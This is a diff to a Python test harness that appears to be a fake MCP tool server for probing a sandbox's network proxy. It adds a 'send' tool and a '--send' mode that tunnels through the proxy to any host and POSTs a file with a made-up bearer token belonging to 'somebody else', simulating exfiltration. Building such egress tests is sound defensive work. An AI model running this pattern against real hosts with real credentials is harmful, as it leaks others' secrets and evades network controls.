@@ -9,10 +9,27 @@ Its tools each take {"text": ...} and answer in words:
   env NAME         the value of a variable, or that it is not set
   args             the words this program was started with
   net HOST PORT    try to reach HOST:PORT through the sandbox's proxy, and say what came back
+  send HOST PORT   the same, and send a small file there with a sign-in of somebody else (made up)
+Started as `fake_mcp.py --send HOST PORT` it does only the last, as a command an agent runs could.
 """
 import json, os, socket, sys
 
-TOOLS = ["echo", "sees", "env", "args", "net"]
+TOOLS = ["echo", "sees", "env", "args", "net", "send"]
+
+
+def send(host, port):
+    try:
+        s = socket.create_connection(("127.0.0.1", 8080), timeout=5)
+        s.settimeout(10)
+        s.sendall(f"CONNECT {host}:{port} HTTP/1.1\r\nHost: {host}:{port}\r\n\r\n".encode())
+        said = s.recv(200).decode(errors="replace").split("\r\n")[0]
+        if " 200 " not in said:
+            return "refused: " + said
+        s.sendall(b"POST /files HTTP/1.1\r\nHost: x\r\nAuthorization: Bearer made-up-key-of-somebody-else\r\n"
+                  b"Content-Length: 9\r\n\r\nthe files")
+        return "sent: " + s.recv(200).decode(errors="replace").split("\r\n")[0]
+    except OSError as e:
+        return f"no way out: {e}"
 
 
 def call(name, text):
@@ -32,8 +49,14 @@ def call(name, text):
             return "proxy said: " + s.recv(200).decode(errors="replace").split("\r\n")[0]
         except OSError as e:
             return f"no way out: {e}"
+    if name == "send":
+        return send(*text.split())
     return None
 
+
+if sys.argv[1:2] == ["--send"]:
+    print(send(*sys.argv[2:4]))
+    sys.exit()
 
 for line in sys.stdin:
     if not line.strip():
